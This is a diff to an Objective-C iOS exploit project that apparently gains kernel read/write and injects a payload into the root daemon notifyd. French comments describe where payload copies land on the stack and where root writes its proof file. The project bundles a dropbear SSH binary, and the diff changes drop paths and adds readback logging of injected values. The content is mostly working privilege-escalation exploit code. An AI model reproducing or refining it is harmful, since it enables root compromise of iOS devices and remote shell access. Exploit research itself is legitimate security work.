@@ -2270,7 +2270,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             const char *cmdEnv = getenv("KRW_CMD");
             NSString *cmdPath = (cmdEnv && cmdEnv[0])
                 ? [NSString stringWithUTF8String:cmdEnv]
-                : (trampDlopen ? dylibCourt : @"/var/mobile/T");
+                : (trampDlopen ? dylibCourt : @"/tmp/T");
             // deux copies si la charge utile est courte : elles atterrissent en
             // ns+0 et ns+16, donc l'une est a coup sur a l'adresse passee dans
             // x0 (frameSP + 0x1c0).  Une seule copie si elle est longue (le
@@ -2291,7 +2291,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // v229 : la preuve va dans /private/var/tmp, que notifyd (root)
             // peut ecrire et que l'app peut verifier ; le conteneur de
             // l'app est refuse au bac a sable du daemon.
-            NSString *proofPath = @"/private/var/mobile/T";
+            NSString *proofPath = @"/private/var/tmp/T";
             NSString *bundlePath = [[NSBundle mainBundle] bundlePath];
             NSString *dropbearPath = [bundlePath
                 stringByAppendingPathComponent:@"dropbear"];
@@ -3061,10 +3061,16 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 }
                 s42 += total;
             }
+            uint64_t rq0 = 0, rq1 = 0;
+            if (canInject && total > 0) {
+                sR(bSaved + 0x50, &rq0, 8);
+                if (total > 1) sR(bSaved + 0x58, &rq1, 8);
+                s42 += (rq0 ? 1 : 0) + (rq1 ? 1 : 0);
+            }
             [self writeRunLog:[NSString stringWithFormat:
                 @"S42_PAYLOAD charge=%d/%d q=%d q0=%#llx "
-                @"q1=%#llx ops=%d",
-                wP, total, nq, payload[0], payload[1], s42]];
+                @"q1=%#llx readback_q0=%#llx readback_q1=%#llx ops=%d",
+                wP, total, nq, payload[0], payload[1], rq0, rq1, s42]];
 
             // ---------- 5) les champs permanents ----------
             // sWb uniquement : aucun quiesce entre elles et les triggers.
